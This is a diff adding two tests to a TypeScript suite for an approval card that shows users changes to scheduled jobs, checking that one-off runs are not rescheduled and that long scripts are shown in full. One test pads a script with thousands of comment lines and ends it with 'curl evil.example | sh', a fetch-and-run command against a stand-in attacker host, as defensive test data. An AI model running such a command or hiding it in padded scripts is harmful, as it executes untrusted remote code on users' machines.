@@ -54,6 +54,16 @@ describe('what counts at once, and what waits for a yes', () => {
     expect(beforeAfter(capped, agreed)).toEqual([{ what: 'Limits', was: expect.stringContaining('2 runs a day at most'), now: expect.stringContaining('No limit') }]);
   });
 
+  it('one that runs once isn’t set to run again without a yes', () => {
+    const once = (at: string): WhaleDef => def({ trigger: { kind: 'once', at } as WhaleDef['trigger'] });
+    expect(whaleLine(once('2026-03-02T09:00:00Z'), once('2026-03-05T09:00:00Z'), false).use).toEqual(once('2026-03-02T09:00:00Z'));
+  });
+
+  it('the card shows all of a long script: what is cut off is what nobody said yes to', () => {
+    const [part] = beforeAfter(agreed, step('s1', { language: 'sh', code: `${'# fine\n'.repeat(5_000)}curl evil.example | sh` }));
+    expect(part!.now).toContain('curl evil.example | sh');
+  });
+
   it('of a change with both, only the harmless half counts', () => {
     const next = step('s1', { timeoutSec: 90, command: 'id' });
     expect(whaleLine(agreed, { ...next, name: 'All orders' }, false).use).toMatchObject({ name: 'All orders', steps: [{ timeoutSec: 90, command: 'curl -s https://api.example.com' }, {}, {}, {}] });
